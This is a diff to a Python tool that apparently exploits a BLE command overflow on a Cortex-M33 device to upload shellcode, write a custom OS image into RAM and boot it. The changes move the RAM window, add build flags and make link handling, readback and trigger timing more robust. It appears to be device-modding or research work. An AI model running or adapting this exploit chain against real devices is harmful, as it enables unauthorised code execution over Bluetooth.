@@ -12,10 +12,10 @@ Chain:
   1. install ``upload_shell.bin`` with the proven subcmd-7 overflow span;
   2. send ``M6B`` once, then one ``W`` + 8 bytes per BLE message (the 2021
      dispatcher hands the gate only the first 9-byte frame), into the
-     window 0x20060000..0x20070000;
+     window 0x20063800..0x20067000;
   3. install ``ram_shell.bin`` and read the window back, compare SHA-256;
      differing 8-byte blocks are re-armed and rewritten;
-  4. install ``ramboot.bin`` (assembled with RAMBOOT_ADDR=0x20060000) and
+  4. install ``ramboot.bin`` (assembled with RAMBOOT_ADDR=0x20063800) and
      send one trigger frame.  The shell switches VTOR/MSP and starts the OS.
 
 Nothing here writes flash.  Run stages separately to inspect the band
@@ -43,6 +43,7 @@ import pathlib
 import struct
 import subprocess
 import sys
+import time
 
 HERE = pathlib.Path(__file__).parent
 ROOT = HERE.parents[1]
@@ -61,8 +62,8 @@ from live_dump import (ADDR, BUF, COUNT, FAKE_VT_OFF,  # noqa: E402
                        KEY_FILE, PATH, build_span, cmd32_payload, messages,
                        one_shot, send_frames, split_frames, wait_for_body)
 
-RAM_IMAGE = 0x20060000
-WINDOW_END = 0x20070000
+RAM_IMAGE = 0x20063800
+WINDOW_END = 0x20067000
 BLOCK = 8
 UPLOAD_SHELL = HERE / "upload_shell.S"
 RAM_SHELL = HERE / "ram_shell.S"
@@ -81,14 +82,18 @@ def build_artifacts() -> tuple[bytes, bytes, bytes, bytes]:
     raw = WORK / "os_ram.bin"
     tool([TOOL / "arm-zephyr-eabi-gcc", "-mcpu=cortex-m33", "-mthumb",
          "-nostdlib", "-ffreestanding", "-fno-builtin",
-         "-fno-stack-protector", "-O2",
+         "-fno-stack-protector", "-O2", "-ffunction-sections",
+         "-fdata-sections", "-Wl,--gc-sections",
          "-I", OS, "-I", STAGE1, "-I", CMAC, "-I", NVMS, "-I", HERE,
-         "-DOS_RAM_BOOT", "-DOS_RAM_LINK", "-Wl,--build-id=none",
+         "-DOS_RAM_BOOT", "-DOS_RAM_LINK", "-DOS_CMAC_FROM_FLASH",
+         "-DOS_WARM_ATTACH",
+         "-Wl,--build-id=none",
          "-T", OS / "os_skeleton_ram.ld", "-o", elf,
          OS / "os_startup.S", OS / "os_skeleton.c",
          OS / "os_libc.c", OS / "ble_hci.c", OS / "ble_gatts.c",
          CMAC / "cmac_cmi.c", STAGE1 / "qspi_stage1.c",
          STAGE1 / "qspi_stage1_boot.c", CMAC / "cmac_boot.c",
+         CMAC / "cmac_pdc.c",
          NVMS / "nvms_record.c"])
     tool([TOOL / "arm-zephyr-eabi-objcopy", "-O", "binary", elf, raw])
     image = raw.read_bytes()
@@ -170,6 +175,23 @@ async def install(client, shell: bytes, seed: int, wait: float) -> bool:
         print("  LINK LOST during the overflow", flush=True)
         return False
     await asyncio.sleep(wait)
+    got = messages(list(client.frames))
+    for tag, body in got:
+        print(f"  overflow reply tag={tag[0]:02x}{tag[1]:02x} "
+              f"body={body.hex(' ')}", flush=True)
+    if not any(body[:2] == b"\x08\x01" for _tag, body in got):
+        print("  no 08 01: the 0x0032 token is not set (auth first, then "
+              "use --no-auth)", flush=True)
+        return False
+    # The overflow tail keeps the controller busy for a moment; an immediate
+    # write can drop the link, so let the 2021 channel settle first.
+    for _ in range(5):
+        await asyncio.sleep(1.0)
+        if not getattr(client.client, "is_connected", True):
+            print("  link dropped after the overflow", flush=True)
+            return False
+    client.frames.clear()
+    print("  link settled", flush=True)
     return True
 
 
@@ -189,7 +211,15 @@ async def command(client, payload: bytes, magic: bytes, addr: int,
 async def send_request(client, payload: bytes, wait: float,
                        seed: int = 0x31) -> bool:
     """Send one 9-byte gate request (single frame) and pace the link."""
-    if not await one_shot(client, payload, 0, seed, client.mtu):
+    ok = getattr(client.client, "is_connected", True)
+    print(f"  -> {payload[:3]!r} connected={ok}", flush=True)
+    try:
+        wrote = await one_shot(client, payload, 0, seed, client.mtu)
+    except Exception as exc:  # noqa: BLE001
+        print(f"  write raised {exc!r}, connected="
+              f"{getattr(client.client, 'is_connected', None)}", flush=True)
+        raise
+    if not wrote:
         return False
     await asyncio.sleep(wait)
     return True
@@ -227,12 +257,15 @@ async def readback(client, length: int, wait: float, chunk: int = 1016
     while len(out) < length:
         addr = RAM_IMAGE + len(out)
         n = min(chunk, length - len(out))
-        payload = b"M6R" + struct.pack("<IH", addr, n)
+        # The read gate and matcher need at least a 4-byte body; ask for
+        # four bytes and keep the tail when the image ends unaligned.
+        ask = n if n >= 4 else 4
+        payload = b"M6R" + struct.pack("<IH", addr, ask)
         body = await command(client, payload, b"M6R1", addr, wait)
-        if body is None or len(body) != 8 + n:
+        if body is None or len(body) != 8 + ask:
             print(f"ABORT: readback {addr:#x}+{n} failed", flush=True)
             return None
-        out += body[8:]
+        out += body[8:8 + n]
         print(f"  {len(out)}/{length} read", flush=True)
     return bytes(out)
 
@@ -333,11 +366,22 @@ async def run(args) -> int:
             print("triggering: the link should drop and the OS advertise",
                   flush=True)
             client.frames.clear()
+            t0 = time.monotonic()
             if not await one_shot(
                     client, b"M6B" + struct.pack("<I", 0) + bytes(2),
                     0, 0x31, client.mtu):
                 print("trigger frame write failed", flush=True)
-            await asyncio.sleep(args.wait * 2)
+            dropped = False
+            for _ in range(40):
+                await asyncio.sleep(0.25)
+                if not getattr(client.client, "is_connected", True):
+                    dropped = True
+                    print(f"link dropped {time.monotonic() - t0:.2f}s "
+                          f"after the trigger", flush=True)
+                    break
+            if not dropped:
+                print("link still up 10s after the trigger (ramboot did not "
+                      "run?)", flush=True)
             print("trigger sent; scan for the OS advertisement", flush=True)
     finally:
         try:
@@ -355,7 +399,7 @@ def main() -> int:
     ap.add_argument("--execute", action="store_true")
     ap.add_argument("--i-understand-ram-write", action="store_true")
     ap.add_argument("--no-auth", action="store_true")
-    ap.add_argument("--mtu", type=int, default=0)
+    ap.add_argument("--mtu", type=int, default=23)
     ap.add_argument("--wait", type=float, default=1.0)
     ap.add_argument("--delay", type=float, default=0.04,
                     help="pause between 8-byte block requests")
